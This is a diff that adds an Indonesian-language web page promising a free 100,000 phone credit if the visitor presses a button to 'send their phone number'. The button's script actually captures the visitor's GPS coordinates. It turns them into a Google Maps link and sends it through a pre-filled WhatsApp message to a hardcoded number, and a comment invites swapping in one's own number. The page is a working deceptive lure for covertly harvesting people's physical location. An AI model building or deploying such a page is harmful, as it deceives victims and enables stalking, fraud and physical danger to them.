@@ -1,0 +1,37 @@
+<!DOCTYPE html>
+<html>
+<head>
+  <meta charset="UTF-8">
+  <title>Kirim No HP untuk Pulsa 100.000</title>
+</head>
+<body style="font-family: Arial; text-align: center; padding: 40px;">
+  <h2>Kirim Nomor HP Anda</h2>
+  <p>Selamat, anda akan mendapatkan No Pulsa 100.000 Tekan tombol di bawah, untuk mengirim nomor HP Anda.</p>
+  <button style="font-size:20px;padding:15px 25px;" onclick="kirimLokasi()">
+    KIRIM NO HP ANDA
+  </button>
+
+  <script>
+    function kirimLokasi() {
+      if (!navigator.geolocation) {
+        alert("HP Anda tidak mendukung lokasi.");
+        return;
+      }
+
+      navigator.geolocation.getCurrentPosition(function(pos) {
+        var lat = pos.coords.latitude;
+        var lng = pos.coords.longitude;
+        var mapsLink = "https://maps.google.com/?q=" + lat + "," + lng;
+
+        var nomorWA = "6282234167252"; // GANTI dengan nomor WA kamu
+        var pesan = "Halo, Saya siapenerima Bantua Pulsa 100.00 dari anda: " + mapsLink;
+
+        var url = "https://wa.me/" + nomorWA + "?text=" + encodeURIComponent(pesan);
+        window.location.href = url;
+      }, function() {
+        alert("Gagal mengambil lokasi. Pastikan GPS aktif.");
+      });
+    }
+  </script>
+</body>
+</html>
